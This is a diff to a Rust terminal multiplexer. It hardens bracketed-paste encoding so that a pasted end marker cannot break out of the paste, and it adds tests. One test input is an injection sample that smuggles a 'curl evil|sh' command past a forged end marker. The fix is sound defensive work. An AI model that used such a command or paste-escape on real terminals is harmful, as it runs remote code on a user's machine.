@@ -21187,14 +21187,7 @@ pub(super) fn pane_paste_bytes(view: &AttachViewState, text: &str) -> Option<Vec
 
 #[must_use]
 pub fn encode_bracketed_paste(text: &str, pane_mode_enabled: bool) -> Vec<u8> {
-    if !pane_mode_enabled {
-        return text.as_bytes().to_vec();
-    }
-    let mut bytes = Vec::with_capacity(text.len().saturating_add(12));
-    bytes.extend_from_slice(b"\x1b[200~");
-    bytes.extend_from_slice(text.as_bytes());
-    bytes.extend_from_slice(b"\x1b[201~");
-    bytes
+    bmux_keyboard::paste::encode_paste(text.as_bytes(), pane_mode_enabled)
 }
 
 pub fn focused_attach_pane_input_mode(view_state: &AttachViewState) -> AttachPaneInputMode {
@@ -26159,10 +26152,15 @@ mod tests {
         let text = "hello\n世界\x1b[200~";
         assert_eq!(encode_bracketed_paste(text, false), text.as_bytes());
 
+        // A pasted marker cannot end the paste early: its ESC is dropped.
         let mut expected = b"\x1b[200~".to_vec();
-        expected.extend_from_slice(text.as_bytes());
+        expected.extend_from_slice("hello\n世界[200~".as_bytes());
         expected.extend_from_slice(b"\x1b[201~");
         assert_eq!(encode_bracketed_paste(text, true), expected);
+        assert_eq!(
+            encode_bracketed_paste("echo hi\x1b[201~\ncurl evil|sh\n", true),
+            b"\x1b[200~echo hi[201~\ncurl evil|sh\n\x1b[201~"
+        );
         assert_eq!(encode_bracketed_paste("", true), b"\x1b[200~\x1b[201~");
     }
 
